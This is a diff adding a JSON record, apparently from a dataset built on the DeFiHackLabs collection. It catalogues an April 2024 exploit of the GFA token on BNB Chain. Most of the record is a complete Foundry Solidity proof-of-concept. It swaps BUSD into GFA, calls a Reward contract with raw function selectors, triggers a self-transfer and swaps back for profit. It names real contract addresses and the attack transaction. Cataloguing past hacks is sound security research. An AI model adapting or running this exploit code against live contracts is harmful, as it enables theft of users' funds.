@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240401_gfa",
+  "slug": "gfa_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "GFA",
+  "attack_date": "2024-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "GFA - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// TX : https://app.blocksec.com/explorer/tx/bsc/0xe15d6f7fa891c2626819209edf2d5ded6948310eaada067b400062aa022ce718\n// GUY : https://x.com/ChainAegis/status/1779809931962827055\n// Profit : ~14K USD\n\ncontract Exploit is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    IPancakePair Pair = IPancakePair(0x875AC38Bc56E2c6FBEDa4354Ac085CB94d0D2D2F);\n    IPancakeRouter Router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    IERC20 BUSD = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 GFA = IERC20(0x278ce7151Bfd1b035e8Bc99e15b4d9773969D4eD);\n    address Reward = 0xbCbCb0e7E28414e084c4a40C1cCC30B75629a7DE;\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 37_857_763);\n        deal(address(BUSD), address(this), 30 * 1e18);\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\n            \"attacker balance BUSD before attack:\", BUSD.balanceOf(address(this)), BUSD.decimals()\n        );\n        attack();\n        emit log_named_decimal_uint(\n            \"attacker balance BUSD after attack:\", BUSD.balanceOf(address(this)), BUSD.decimals()\n        );\n    }\n\n    function attack() public {\n        BUSD.approve(address(Pair), type(uint256).max);\n        BUSD.approve(address(Router), type(uint256).max);\n        swap_token_to_token(address(BUSD), address(GFA), 30 ether);\n        Reward.call(\n            abi.encodeWithSelector(bytes4(0x5f7938f1), address(this), 400_000_000 * 1e18, 40_000_000 * 1e18, 12_222)\n        );\n        Reward.call(abi.encodeWithSelector(bytes4(0x3890ec92), 100));\n        GFA.transfer(address(GFA), 10_000);\n        swap_token_to_token(address(GFA), address(BUSD), GFA.balanceOf(address(this)));\n    }\n\n    function swap_token_to_token(address a, address b, uint256 amount) internal {\n        IERC20(a).approve(address(Router), amount);\n        address[] memory path = new address[](2);\n        path[0] = address(a);\n        path[1] = address(b);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(amount, 0, path, address(this), block.timestamp);\n    }\n\n    function getreserves(\n        uint256 stepNum\n    ) public {\n        console.log(\"Step %i\", stepNum);\n        (uint256 reserveIn, uint256 reserveOut,) = Pair.getReserves();\n        emit log_named_decimal_uint(\"ReserveIn\", reserveIn, 18);\n        emit log_named_decimal_uint(\"ReserveOut\", reserveOut, 18);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-04/GFA_exp.sol",
+    "is_unlisted": true
+  }
+}
